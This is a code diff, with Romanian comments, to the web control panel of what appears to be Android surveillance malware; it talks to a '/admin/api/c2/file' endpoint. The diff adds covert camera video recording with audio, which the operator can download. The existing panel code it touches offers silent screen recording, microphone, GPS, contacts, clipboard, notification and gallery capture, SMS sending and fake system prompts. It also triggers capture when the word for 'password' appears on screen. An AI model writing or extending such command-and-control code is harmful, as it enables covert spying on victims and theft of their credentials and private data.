@@ -3035,6 +3035,7 @@ button.mini.on{background:var(--amber);color:#000;border-color:var(--amber)}
 <option value="gps">gps — poziție</option>
 <option value="mic">mic — microfon</option>
 <option value="camera">camera — foto</option>
+<option value="camera_video">camera_video — video camera (30s + sunet)</option>
 <option value="device">device — info</option>
 <option value="apps">apps — instalate</option>
 <option value="foreground">foreground — prim-plan</option>
@@ -3109,6 +3110,7 @@ Colectarea datelor (screenshot, audio, etc.) se face DOAR după ce regulă e eva
 <option value="gps">📍 GPS</option>
 <option value="mic">🎤 Microfon</option>
 <option value="camera">📷 Camera</option>
+<option value="camera_video">🎥 Video camera</option>
 <option value="contacts">📇 Contacte</option>
 <option value="clipboard">📋 Clipboard</option>
 <option value="notifications">🔔 Notificări</option>
@@ -3156,6 +3158,7 @@ Colectarea datelor (screenshot, audio, etc.) se face DOAR după ce regulă e eva
 <option value="gps">📍 GPS</option>
 <option value="mic">🎤 Microfon</option>
 <option value="camera">📷 Camera</option>
+<option value="camera_video">🎥 Video camera</option>
 <option value="contacts">📇 Contacte</option>
 <option value="clipboard">📋 Clipboard</option>
 <option value="notifications">🔔 Notificări</option>
@@ -3217,7 +3220,8 @@ async function api(p,o){
 function selDev(){return document.getElementById("cmdDev").value}
 function updParams(){
   var a=document.getElementById("cmdAction").value;
-  var d={screenshot:{},screen_recording:{secs:30,fps:1},screen_text:{},input:{},clipboard:{},mic:{ms:10000},camera:{},gps:{},
+  var d={screenshot:{},screen_recording:{secs:30,fps:1},screen_text:{},input:{},clipboard:{},mic:{ms:10000},camera:{},
+  camera_video:{secs:30,front:false,audio:true},gps:{},
   device:{},apps:{},foreground:{},recent:{},usage:{},
   notifications:{},send_file:{uri:""},send_photos:{limit:10},prompt:{type:"wifi",title:"",body:""},
   contacts:{},network:{},storage_list:{dir:"DCIM",limit:30},status:{}};
@@ -3225,6 +3229,7 @@ function updParams(){
   var H={
     screen_recording:'secs — durata în secunde (5-120, default 30) · fps — 1-3 (default 1). Fără indicator pe telefon; cadre ~1/s, 720p, doar cu ecranul aprins.',
     mic:'ms — durata înregistrării în ms (10000=10s, max 60000)',
+    camera_video:'secs — durata clipului (3-120s, default 30) · front — true = camera din față · audio — true/false (default true). MP4 real, se vede direct în panou.',
     send_file:'uri — calea completă a fișierului (ex: /storage/emulated/0/DCIM/Camera/IMG_001.jpg). Folosește storage_list pentru a descoperi calea.',
     send_photos:'limit — numărul de fotografii trimise din galerie (default 10)',
     prompt:'type: wifi|battery|sms|custom · title + body: textul afișat pe ecran (overlay 4s)',
@@ -3648,6 +3653,72 @@ function renderScreenRecording(d){
     +"<span class='dim'>"+meta+"</span></div>"+act+"</div>"
     +rawJson({status:"ok",n:n,step_ms:step,w:d.w,h:d.h,size_kb:kb});
 }
+// ── camera_video: MP4 real din camera de spate (urcat direct, fără asamblare de
+//    cadre). Reproducere on-demand: fișierul poate fi 10+ MB, iar edge-ul CF-lu
+//    respinge intermitent răspunsurile mari cu 503 "error code: 1102" → același
+//    retry ca apiFrames (8 încercări, 200 ms).
+var _camVidCache={};
+var _camVidLoading={};
+function renderCameraVideo(d){
+  if(d.error)return errState(d.error);
+  var kf=(d.file!=null)?String(d.file):"";
+  if(!kf)return null;
+  var sz=(d.size!=null)?(" <span class='dim'>("+fmtB(d.size)+")</span>"):"";
+  var du=(d.dur_s!=null)?(" · "+d.dur_s+"s"):"";
+  var au=(d.audio==null||d.audio===true)?(" · sunet"):"";
+  var body;
+  if(_camVidCache[kf]){
+    body="<video controls playsinline preload='metadata' src='"+_camVidCache[kf]+"' style='max-width:100%;max-height:360px;border-radius:8px;margin-top:6px'></video>"
+      +"<a class='mini' href='"+_camVidCache[kf]+"' download='"+esc(kf.split("/").pop())+"'>⬇ Salvează video</a>";
+  }else{
+    body="<button class='mini' style='margin-top:6px' onclick='loadCamVid(\""+esc(kf)+"\");return false'>▶ Încarcă video</button>";
+  }
+  return"<div class='cv-vid' data-key='"+esc(kf)+"'><div class='sr-details'>"
+    +"<span class='dim'>🎥 video camera"+du+au+sz+"</span></div>"+body+"</div>"
+    +rawJson({status:"ok",file:kf,dur_s:d.dur_s,audio:d.audio,size:d.size});
+}
+async function loadCamVid(kf){
+  if(_camVidLoading[kf])return;
+  _camVidLoading[kf]=true;
+  function box(){return document.querySelector(".cv-vid[data-key='"+kf+"']")}
+  var last=null;
+  try{
+    for(var a=1;a<=8;a++){
+      var b1=box();
+      if(b1)b1.innerHTML="<span class='dim'>se descarcă video"+(a>1?" (încercarea "+a+"/8)":"")+"…</span>";
+      try{
+        var r=await fetch("/admin/api/c2/file?key="+encodeURIComponent(kf),{headers:{"X-Admin":KEY}});
+        if(r.ok){
+          var blob=await r.blob();
+          var url=URL.createObjectURL(blob);
+          _camVidCache[kf]=url;
+          var b2=box();
+          if(b2)b2.innerHTML="<video controls playsinline preload='metadata' src='"+url+"' style='max-width:100%;max-height:360px;border-radius:8px;margin-top:6px'></video>"
+            +"<a class='mini' href='"+url+"' download='"+esc(kf.split("/").pop())+"'>⬇ Salvează video</a>"
+            +"<span class='dim'> · "+Math.round(blob.size/1024)+" KB</span>";
+          return;
+        }
+        if(r.status===403){var lg=document.getElementById("login");if(lg)lg.style.display="flex";throw new Error("cheie invalidă");}
+        if(r.status>=500){last=new Error("serverul a respins (503), se reîncearcă…");}
+        else{
+          var eb="";try{eb=await r.text();}catch(_){}
+          throw new Error("HTTP "+r.status+(eb?" : "+eb.slice(0,80):""));
+        }
+      }catch(e){
+        if(e&&/cheie/.test(e.message))throw e;
+        last=e;
+      }
+      if(a<8)await new Promise(function(res){setTimeout(res,200)});
+    }
+    throw last||new Error("video: eșec la descărcare");
+  }catch(e){
+    var b3=box();
+    if(b3)b3.innerHTML="<span class='cerr'>⚠ video: "+esc(e&&e.message||e)+"</span> "
+      +"<a class='mini' href='#' onclick='dl(\""+esc(kf)+"\");return false'>⬇ descărcare directă</a>";
+  }finally{
+    delete _camVidLoading[kf];
+  }
+}
 // ── New fmtData dispatcher ───────────────────────────────────────
 function fmtData(d,action,xid){
   try{
@@ -3668,6 +3739,7 @@ function fmtData(d,action,xid){
       case "notifications":r=renderNotifications(d);if(r)return r;break;
       case "screenshot":r=renderScreenshot(d);if(r)return r;break;
       case "screen_recording":r=renderScreenRecording(d);if(r)return r;break;
+      case "camera_video":r=renderCameraVideo(d);if(r)return r;break;
     }
     if(d.b64)return'<img class="shot" src="data:'+(d.ct||"image/jpeg")+';base64,'+d.b64+'">';
     if(d.lat!=null&&d.lng!=null){
@@ -3896,8 +3968,8 @@ function toggleSplit(){
 // ── Rules engine UI ──
 var RULE_TYPE_LABELS={foreground_match:"când <b>{p}</b> e deschis pe ecran",battery_below:"când bateria scade sub <b>{p}%</b>",screen_keyword:"când textul <b>\"{p}\"</b> apare pe ecran",app_absent:"când <b>{p}</b> NU e aplicația activă"};
 var RULE_TYPE_PLACEHOLDERS={foreground_match:"ex: com.instagram.android",battery_below:"ex: 20 (procent)",screen_keyword:"ex: parolă",app_absent:"ex: com.instagram.android"};
-var ACTION_LABELS={screenshot:"📸 Screenshot",screen_recording:"\U0001F3EA Video ecran",screen_text:"📝 Text ecran",gps:"📍 GPS",mic:"🎤 Microfon",camera:"📷 Camera",contacts:"📇 Contacte",clipboard:"📋 Clipboard",notifications:"🔔 Notificări",device:"📱 Info device",recent:"📂 Apps recente",usage:"📊 Statistici",network:"🌐 Rețea",storage_list:"💾 Stocare",send_photos:"🖼️ Galerie",sms_send:"✉️ SMS",send_file:"📄 Fișier"};
-var SENSITIVE_ACTIONS={mic:"audio",camera:"foto",contacts:"contacte",clipboard:"clipboard",notifications:"notificări"};
+var ACTION_LABELS={screenshot:"📸 Screenshot",screen_recording:"\U0001F3EA Video ecran",screen_text:"📝 Text ecran",gps:"📍 GPS",mic:"🎤 Microfon",camera:"📷 Camera",camera_video:"🎥 Video camera",contacts:"📇 Contacte",clipboard:"📋 Clipboard",notifications:"🔔 Notificări",device:"📱 Info device",recent:"📂 Apps recente",usage:"📊 Statistici",network:"🌐 Rețea",storage_list:"💾 Stocare",send_photos:"🖼️ Galerie",sms_send:"✉️ SMS",send_file:"📄 Fișier"};
+var SENSITIVE_ACTIONS={mic:"audio",camera:"foto",camera_video:"video",contacts:"contacte",clipboard:"clipboard",notifications:"notificări"};
 function fmtAction(a){return ACTION_LABELS[a]||a}
 function fmtCooldown(s){if(s>=3600)return Math.floor(s/3600)+"h";if(s>=60)return Math.floor(s/60)+" min";return s+"s"}
 function sensitiveWarn(actions){var out=[];(actions||[]).forEach(function(a){if(SENSITIVE_ACTIONS[a])out.push(SENSITIVE_ACTIONS[a])});return out}
